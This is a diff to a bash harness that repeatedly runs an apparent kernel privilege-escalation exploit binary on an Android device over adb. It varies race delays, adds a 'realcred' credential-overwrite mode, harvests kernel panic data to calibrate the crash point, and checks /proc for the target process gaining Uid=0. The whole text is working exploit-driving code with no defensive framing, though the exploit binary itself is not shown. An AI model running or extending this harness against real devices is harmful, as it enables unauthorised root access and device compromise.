@@ -5,8 +5,8 @@
 cd "$(dirname "$0")/../.." || exit 1
 MAX=${1:-200}
 DEV=192.168.31.142:5555
-BIN=tmp/root/bin/glf.p114
-EXP=fb84154cfedbb1c1303a5ad4626554be
+BIN=tmp/root/bin/glf.p115
+EXP=62d186ce9067c922a42888e524678c35
 LOG=tmp/root/cred_attempts.log
 BASE="$(grep -oP 'ENVS="\K[^"]+' tmp/root/stage7.sh)"
 DELAYS="500 300 700 500 400 900 500 250"
@@ -47,8 +47,9 @@ for A in $(seq 1 "$MAX"); do
   grab_kp   # ★A598: 抓上一轮崩溃留下的 KP（fault 值就是落点标定/崩溃点）
 
   IDX=$(( (A-1) % 8 )); TD=$(echo $DELAYS | cut -d' ' -f$((IDX+1)))
-  MODE=payload; PAT=""
-  if [ $(( A % 4 )) -eq 0 ]; then MODE=pattern; PAT="G12_STAMP_PATTERN=1"; fi
+  MODE=cred; PAT=""
+  if [ $(( A % 4 )) -eq 0 ]; then MODE=pattern; PAT="G12_STAMP_PATTERN=1"
+  elif [ $(( A % 2 )) -eq 0 ]; then MODE=realcred; PAT="G12_CRED_REAL=1"; fi
   E="$BASE G12_MMAP_EV=1 G12_T2_DELAY=$TD $PAT"
   echo "mode=$MODE T2_DELAY=$TD $PAT" | tee -a $LOG
 
@@ -70,14 +71,21 @@ for A in $(seq 1 "$MAX"); do
     [ -z "$(echo "$R" | tr -d ' ')" ] && continue
     SAW="$R"
     case "$R" in *"47530000"*) HIT=1; break ;; esac
+    if [ $(( A % 2 )) -eq 0 ] && [ $(( A % 4 )) -ne 0 ]; then
+      PP=$(timeout 6 adb -s $DEV shell 'pidof glfZ' 2>/dev/null | tr -d '\r')
+      if [ -n "$PP" ]; then
+        UU=$(timeout 6 adb -s $DEV shell "grep -E '^Uid' /proc/$PP/status" 2>/dev/null | tr -d '\r')
+        case "$UU" in *"0	0	0	0"*) echo "★★★[$k] /proc Uid=0 (real_cred): $UU" | tee -a $LOG; HIT=2; break ;; esac
+      fi
+    fi
   done
   echo "ev: ${SAW:-无}" | tee -a $LOG
   P=$(timeout 8 adb -s $DEV shell 'pidof glfZ' 2>/dev/null | tr -d '\r')
   [ -n "$P" ] && timeout 8 adb -s $DEV shell "grep -E '^(Name|Uid)' /proc/$P/status" 2>/dev/null | tr -d '\r' | tee -a $LOG
   echo "marks: $(timeout 10 adb -s $DEV shell 'tr "|" "\n" < /sdcard/gl_marks.txt 2>/dev/null | tail -3' 2>/dev/null | tr -d '\r' | tr '\n' ' ')" | tee -a $LOG
 
-  if [ "$HIT" = "1" ]; then
-    echo "★★★ HIT uid=0 (attempt $A mode=$MODE delay=$TD)" | tee -a $LOG
+  if [ "$HIT" = "1" ] || [ "$HIT" = "2" ]; then
+    echo "★★★ HIT($HIT) uid=0 (attempt $A mode=$MODE delay=$TD)" | tee -a $LOG
     timeout 20 adb -s $DEV shell 'cat /proc/$(pidof glfZ)/status 2>/dev/null | head -8' > tmp/root/HIT_proc_$A.txt 2>&1
     exit 0
   fi
